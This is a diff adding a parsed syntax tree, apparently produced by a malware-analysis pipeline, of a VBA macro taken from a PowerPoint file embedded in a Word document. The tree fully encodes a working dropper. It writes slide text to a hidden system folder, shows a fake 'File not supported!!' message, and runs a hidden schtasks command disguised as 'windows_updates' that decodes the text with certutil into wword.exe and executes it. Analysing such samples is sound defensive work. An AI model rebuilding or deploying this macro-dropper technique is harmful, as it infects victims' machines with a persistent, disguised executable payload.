@@ -1,0 +1,971 @@
+case: 2027a5acbfea586f2d814fb57a97dcfce6c9d85c2a18a0df40811006d74aa7e3
+modules:
+- path: scripts/word/embeddings/Microsoft_PowerPoint_97-2003_Presentation.ppt_PowerPoint_Document/VbaProjectStgCompressedAtom_0x3c9cd/Module1.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Module1"'
+    - type: procedure
+      procedure:
+        line: 3
+        end_line: 8
+        name: BracnchExecution
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 5
+          kind:
+            type: call
+            callee:
+              source: CheckFileInFolder
+              kind:
+                type: identifier
+                name: CheckFileInFolder
+            args: []
+            explicit_call: false
+        - line: 6
+          kind:
+            type: call
+            callee:
+              source: ScheduleTask
+              kind:
+                type: identifier
+                name: ScheduleTask
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 9
+        end_line: 22
+        name: CheckFileInFolder
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 10
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: folderPath
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 11
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: fileName
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 12
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: fullPath
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 14
+          kind:
+            type: assignment
+            target:
+              source: folderPath
+              kind:
+                type: identifier
+                name: folderPath
+            value:
+              source: '"C:\~Microsoft365"'
+              kind:
+                type: literal
+                literal: string
+                value: C:\~Microsoft365
+            set: false
+            explicit_let: false
+        - line: 15
+          kind:
+            type: assignment
+            target:
+              source: fileName
+              kind:
+                type: identifier
+                name: fileName
+            value:
+              source: '"support.txt"'
+              kind:
+                type: literal
+                literal: string
+                value: support.txt
+            set: false
+            explicit_let: false
+        - line: 16
+          kind:
+            type: assignment
+            target:
+              source: fullPath
+              kind:
+                type: identifier
+                name: fullPath
+            value:
+              source: folderPath & "\" & fileName
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: folderPath & "\"
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: folderPath
+                      kind:
+                        type: identifier
+                        name: folderPath
+                    right:
+                      source: '"\"'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: \
+                right:
+                  source: fileName
+                  kind:
+                    type: identifier
+                    name: fileName
+            set: false
+            explicit_let: false
+        - line: 17
+          kind:
+            type: if_block
+            condition:
+              source: Dir(fullPath) <> ""
+              kind:
+                type: binary
+                operator: <>
+                left:
+                  source: Dir(fullPath)
+                  kind:
+                    type: call
+                    callee:
+                      source: Dir
+                      kind:
+                        type: identifier
+                        name: Dir
+                    args:
+                    - name: null
+                      value:
+                        source: fullPath
+                        kind:
+                          type: identifier
+                          name: fullPath
+                right:
+                  source: '""'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ''
+            then_branch:
+            - line: 18
+              kind:
+                type: call
+                callee:
+                  source: MsgBox
+                  kind:
+                    type: identifier
+                    name: MsgBox
+                args:
+                - source: '"File not supported!!"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: File not supported!!
+                explicit_call: false
+            else_if_branches: []
+            else_branch:
+            - line: 20
+              kind:
+                type: call
+                callee:
+                  source: Textbox_reader
+                  kind:
+                    type: identifier
+                    name: Textbox_reader
+                args: []
+                explicit_call: false
+    - type: procedure
+      procedure:
+        line: 24
+        end_line: 29
+        name: Test
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 25
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: Charts_Path
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 26
+          kind:
+            type: assignment
+            target:
+              source: Charts_Path
+              kind:
+                type: identifier
+                name: Charts_Path
+            value:
+              source: '"C:\~Microsoft365"'
+              kind:
+                type: literal
+                literal: string
+                value: C:\~Microsoft365
+            set: false
+            explicit_let: false
+        - line: 27
+          kind:
+            type: if_single_line
+            condition:
+              source: Dir(Charts_Path, vbDirectory) = ""
+              kind:
+                type: binary
+                operator: =
+                left:
+                  source: Dir(Charts_Path, vbDirectory)
+                  kind:
+                    type: call
+                    callee:
+                      source: Dir
+                      kind:
+                        type: identifier
+                        name: Dir
+                    args:
+                    - name: null
+                      value:
+                        source: Charts_Path
+                        kind:
+                          type: identifier
+                          name: Charts_Path
+                    - name: null
+                      value:
+                        source: vbDirectory
+                        kind:
+                          type: identifier
+                          name: vbDirectory
+                right:
+                  source: '""'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: ''
+            then_branch:
+            - line: 27
+              kind:
+                type: file_system
+                operation:
+                  type: mk_dir
+                  path:
+                    source: Charts_Path
+                    kind:
+                      type: identifier
+                      name: Charts_Path
+            else_branch: []
+        - line: 28
+          kind:
+            type: file_system
+            operation:
+              type: set_attr
+              path:
+                source: '"C:\~Microsoft365"'
+                kind:
+                  type: literal
+                  literal: string
+                  value: C:\~Microsoft365
+              attributes:
+                source: vbHidden Or vbSystem
+                kind:
+                  type: binary
+                  operator: Or
+                  left:
+                    source: vbHidden
+                    kind:
+                      type: identifier
+                      name: vbHidden
+                  right:
+                    source: vbSystem
+                    kind:
+                      type: identifier
+                      name: vbSystem
+    - type: procedure
+      procedure:
+        line: 30
+        end_line: 37
+        name: Textbox_reader
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 31
+          kind:
+            type: call
+            callee:
+              source: Test
+              kind:
+                type: identifier
+                name: Test
+            args: []
+            explicit_call: false
+        - line: 32
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: myInput
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 33
+          kind:
+            type: assignment
+            target:
+              source: myInput
+              kind:
+                type: identifier
+                name: myInput
+            value:
+              source: ActivePresentation.Slides(1).Shapes(1).TextFrame.TextRange.Text
+              kind:
+                type: member
+                target:
+                  source: ActivePresentation.Slides(1).Shapes(1).TextFrame.TextRange
+                  kind:
+                    type: member
+                    target:
+                      source: ActivePresentation.Slides(1).Shapes(1).TextFrame
+                      kind:
+                        type: member
+                        target:
+                          source: ActivePresentation.Slides(1).Shapes(1)
+                          kind:
+                            type: call
+                            callee:
+                              source: ActivePresentation.Slides(1).Shapes
+                              kind:
+                                type: member
+                                target:
+                                  source: ActivePresentation.Slides(1)
+                                  kind:
+                                    type: call
+                                    callee:
+                                      source: ActivePresentation.Slides
+                                      kind:
+                                        type: member
+                                        target:
+                                          source: ActivePresentation
+                                          kind:
+                                            type: identifier
+                                            name: ActivePresentation
+                                        member: Slides
+                                    args:
+                                    - name: null
+                                      value:
+                                        source: '1'
+                                        kind:
+                                          type: literal
+                                          literal: number
+                                          value: '1'
+                                member: Shapes
+                            args:
+                            - name: null
+                              value:
+                                source: '1'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '1'
+                        member: TextFrame
+                    member: TextRange
+                member: Text
+            set: false
+            explicit_let: false
+        - line: 34
+          kind:
+            type: assignment
+            target:
+              source: textFile
+              kind:
+                type: identifier
+                name: textFile
+            value:
+              source: CreateObject("Scripting.FileSystemObject").CreateTextFile("C:\~Microsoft365\support.txt", True)
+              kind:
+                type: call
+                callee:
+                  source: CreateObject("Scripting.FileSystemObject").CreateTextFile
+                  kind:
+                    type: member
+                    target:
+                      source: CreateObject("Scripting.FileSystemObject")
+                      kind:
+                        type: call
+                        callee:
+                          source: CreateObject
+                          kind:
+                            type: identifier
+                            name: CreateObject
+                        args:
+                        - name: null
+                          value:
+                            source: '"Scripting.FileSystemObject"'
+                            kind:
+                              type: literal
+                              literal: string
+                              value: Scripting.FileSystemObject
+                    member: CreateTextFile
+                args:
+                - name: null
+                  value:
+                    source: '"C:\~Microsoft365\support.txt"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: C:\~Microsoft365\support.txt
+                - name: null
+                  value:
+                    source: 'True'
+                    kind:
+                      type: literal
+                      literal: boolean
+                      value: 'True'
+            set: true
+            explicit_let: false
+        - line: 35
+          kind:
+            type: call
+            callee:
+              source: textFile.Write
+              kind:
+                type: member
+                target:
+                  source: textFile
+                  kind:
+                    type: identifier
+                    name: textFile
+                member: Write
+            args:
+            - source: myInput
+              kind:
+                type: identifier
+                name: myInput
+            explicit_call: false
+        - line: 36
+          kind:
+            type: call
+            callee:
+              source: textFile.Close
+              kind:
+                type: member
+                target:
+                  source: textFile
+                  kind:
+                    type: identifier
+                    name: textFile
+                member: Close
+            args: []
+            explicit_call: false
+    - type: procedure
+      procedure:
+        line: 38
+        end_line: 42
+        name: ScheduleTask
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 39
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: strCommand
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 40
+          kind:
+            type: assignment
+            target:
+              source: strCommand
+              kind:
+                type: identifier
+                name: strCommand
+            value:
+              source: '"schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR ""cmd /c certutil -decode C:\~Microsoft365\support.txt C:\~Microsoft365\wword.exe && C:\~Microsoft365\wword.exe"""'
+              kind:
+                type: literal
+                literal: string
+                value: schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR "cmd /c certutil -decode C:\~Microsoft365\support.txt C:\~Microsoft365\wword.exe && C:\~Microsoft365\wword.exe"
+            set: false
+            explicit_let: false
+        - line: 41
+          kind:
+            type: call
+            callee:
+              source: Shell
+              kind:
+                type: identifier
+                name: Shell
+            args:
+            - source: '"cmd /c " & strCommand'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"cmd /c "'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 'cmd /c '
+                right:
+                  source: strCommand
+                  kind:
+                    type: identifier
+                    name: strCommand
+            - source: vbHide
+              kind:
+                type: identifier
+                name: vbHide
+            explicit_call: false
+    diagnostics: []
+  expressions:
+  - line: 5
+    context: call.callee
+    expression:
+      source: CheckFileInFolder
+      kind:
+        type: identifier
+        name: CheckFileInFolder
+  - line: 6
+    context: call.callee
+    expression:
+      source: ScheduleTask
+      kind:
+        type: identifier
+        name: ScheduleTask
+  - line: 14
+    context: assignment.target
+    expression:
+      source: folderPath
+      kind:
+        type: identifier
+        name: folderPath
+  - line: 14
+    context: assignment.value
+    expression:
+      source: '"C:\~Microsoft365"'
+      kind:
+        type: literal
+        literal: string
+        value: C:\~Microsoft365
+  - line: 15
+    context: assignment.target
+    expression:
+      source: fileName
+      kind:
+        type: identifier
+        name: fileName
+  - line: 15
+    context: assignment.value
+    expression:
+      source: '"support.txt"'
+      kind:
+        type: literal
+        literal: string
+        value: support.txt
+  - line: 16
+    context: assignment.target
+    expression:
+      source: fullPath
+      kind:
+        type: identifier
+        name: fullPath
+  - line: 16
+    context: assignment.value
+    expression:
+      source: folderPath & "\" & fileName
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: folderPath & "\"
+          kind:
+            type: binary
+            operator: '&'
+            left:
+              source: folderPath
+              kind:
+                type: identifier
+                name: folderPath
+            right:
+              source: '"\"'
+              kind:
+                type: literal
+                literal: string
+                value: \
+        right:
+          source: fileName
+          kind:
+            type: identifier
+            name: fileName
+  - line: 17
+    context: if.condition
+    expression:
+      source: Dir(fullPath) <> ""
+      kind:
+        type: binary
+        operator: <>
+        left:
+          source: Dir(fullPath)
+          kind:
+            type: call
+            callee:
+              source: Dir
+              kind:
+                type: identifier
+                name: Dir
+            args:
+            - name: null
+              value:
+                source: fullPath
+                kind:
+                  type: identifier
+                  name: fullPath
+        right:
+          source: '""'
+          kind:
+            type: literal
+            literal: string
+            value: ''
+  - line: 18
+    context: call.callee
+    expression:
+      source: MsgBox
+      kind:
+        type: identifier
+        name: MsgBox
+  - line: 18
+    context: call.arg
+    expression:
+      source: '"File not supported!!"'
+      kind:
+        type: literal
+        literal: string
+        value: File not supported!!
+  - line: 20
+    context: call.callee
+    expression:
+      source: Textbox_reader
+      kind:
+        type: identifier
+        name: Textbox_reader
+  - line: 26
+    context: assignment.target
+    expression:
+      source: Charts_Path
+      kind:
+        type: identifier
+        name: Charts_Path
+  - line: 26
+    context: assignment.value
+    expression:
+      source: '"C:\~Microsoft365"'
+      kind:
+        type: literal
+        literal: string
+        value: C:\~Microsoft365
+  - line: 27
+    context: if_single.condition
+    expression:
+      source: Dir(Charts_Path, vbDirectory) = ""
+      kind:
+        type: binary
+        operator: =
+        left:
+          source: Dir(Charts_Path, vbDirectory)
+          kind:
+            type: call
+            callee:
+              source: Dir
+              kind:
+                type: identifier
+                name: Dir
+            args:
+            - name: null
+              value:
+                source: Charts_Path
+                kind:
+                  type: identifier
+                  name: Charts_Path
+            - name: null
+              value:
+                source: vbDirectory
+                kind:
+                  type: identifier
+                  name: vbDirectory
+        right:
+          source: '""'
+          kind:
+            type: literal
+            literal: string
+            value: ''
+  - line: 27
+    context: filesystem.path
+    expression:
+      source: Charts_Path
+      kind:
+        type: identifier
+        name: Charts_Path
+  - line: 28
+    context: filesystem.path
+    expression:
+      source: '"C:\~Microsoft365"'
+      kind:
+        type: literal
+        literal: string
+        value: C:\~Microsoft365
+  - line: 31
+    context: call.callee
+    expression:
+      source: Test
+      kind:
+        type: identifier
+        name: Test
+  - line: 33
+    context: assignment.target
+    expression:
+      source: myInput
+      kind:
+        type: identifier
+        name: myInput
+  - line: 33
+    context: assignment.value
+    expression:
+      source: ActivePresentation.Slides(1).Shapes(1).TextFrame.TextRange.Text
+      kind:
+        type: member
+        target:
+          source: ActivePresentation.Slides(1).Shapes(1).TextFrame.TextRange
+          kind:
+            type: member
+            target:
+              source: ActivePresentation.Slides(1).Shapes(1).TextFrame
+              kind:
+                type: member
+                target:
+                  source: ActivePresentation.Slides(1).Shapes(1)
+                  kind:
+                    type: call
+                    callee:
+                      source: ActivePresentation.Slides(1).Shapes
+                      kind:
+                        type: member
+                        target:
+                          source: ActivePresentation.Slides(1)
+                          kind:
+                            type: call
+                            callee:
+                              source: ActivePresentation.Slides
+                              kind:
+                                type: member
+                                target:
+                                  source: ActivePresentation
+                                  kind:
+                                    type: identifier
+                                    name: ActivePresentation
+                                member: Slides
+                            args:
+                            - name: null
+                              value:
+                                source: '1'
+                                kind:
+                                  type: literal
+                                  literal: number
+                                  value: '1'
+                        member: Shapes
+                    args:
+                    - name: null
+                      value:
+                        source: '1'
+                        kind:
+                          type: literal
+                          literal: number
+                          value: '1'
+                member: TextFrame
+            member: TextRange
+        member: Text
+  - line: 34
+    context: assignment.target
+    expression:
+      source: textFile
+      kind:
+        type: identifier
+        name: textFile
+  - line: 34
+    context: assignment.value
+    expression:
+      source: CreateObject("Scripting.FileSystemObject").CreateTextFile("C:\~Microsoft365\support.txt", True)
+      kind:
+        type: call
+        callee:
+          source: CreateObject("Scripting.FileSystemObject").CreateTextFile
+          kind:
+            type: member
+            target:
+              source: CreateObject("Scripting.FileSystemObject")
+              kind:
+                type: call
+                callee:
+                  source: CreateObject
+                  kind:
+                    type: identifier
+                    name: CreateObject
+                args:
+                - name: null
+                  value:
+                    source: '"Scripting.FileSystemObject"'
+                    kind:
+                      type: literal
+                      literal: string
+                      value: Scripting.FileSystemObject
+            member: CreateTextFile
+        args:
+        - name: null
+          value:
+            source: '"C:\~Microsoft365\support.txt"'
+            kind:
+              type: literal
+              literal: string
+              value: C:\~Microsoft365\support.txt
+        - name: null
+          value:
+            source: 'True'
+            kind:
+              type: literal
+              literal: boolean
+              value: 'True'
+  - line: 35
+    context: call.callee
+    expression:
+      source: textFile.Write
+      kind:
+        type: member
+        target:
+          source: textFile
+          kind:
+            type: identifier
+            name: textFile
+        member: Write
+  - line: 35
+    context: call.arg
+    expression:
+      source: myInput
+      kind:
+        type: identifier
+        name: myInput
+  - line: 36
+    context: call.callee
+    expression:
+      source: textFile.Close
+      kind:
+        type: member
+        target:
+          source: textFile
+          kind:
+            type: identifier
+            name: textFile
+        member: Close
+  - line: 40
+    context: assignment.target
+    expression:
+      source: strCommand
+      kind:
+        type: identifier
+        name: strCommand
+  - line: 40
+    context: assignment.value
+    expression:
+      source: '"schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR ""cmd /c certutil -decode C:\~Microsoft365\support.txt C:\~Microsoft365\wword.exe && C:\~Microsoft365\wword.exe"""'
+      kind:
+        type: literal
+        literal: string
+        value: schtasks /create /TN windows_updates /SC ONCE /ST 11:11 /TR "cmd /c certutil -decode C:\~Microsoft365\support.txt C:\~Microsoft365\wword.exe && C:\~Microsoft365\wword.exe"
+  - line: 41
+    context: call.callee
+    expression:
+      source: Shell
+      kind:
+        type: identifier
+        name: Shell
+  - line: 41
+    context: call.arg
+    expression:
+      source: '"cmd /c " & strCommand'
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: '"cmd /c "'
+          kind:
+            type: literal
+            literal: string
+            value: 'cmd /c '
+        right:
+          source: strCommand
+          kind:
+            type: identifier
+            name: strCommand
+  - line: 41
+    context: call.arg
+    expression:
+      source: vbHide
+      kind:
+        type: identifier
+        name: vbHide
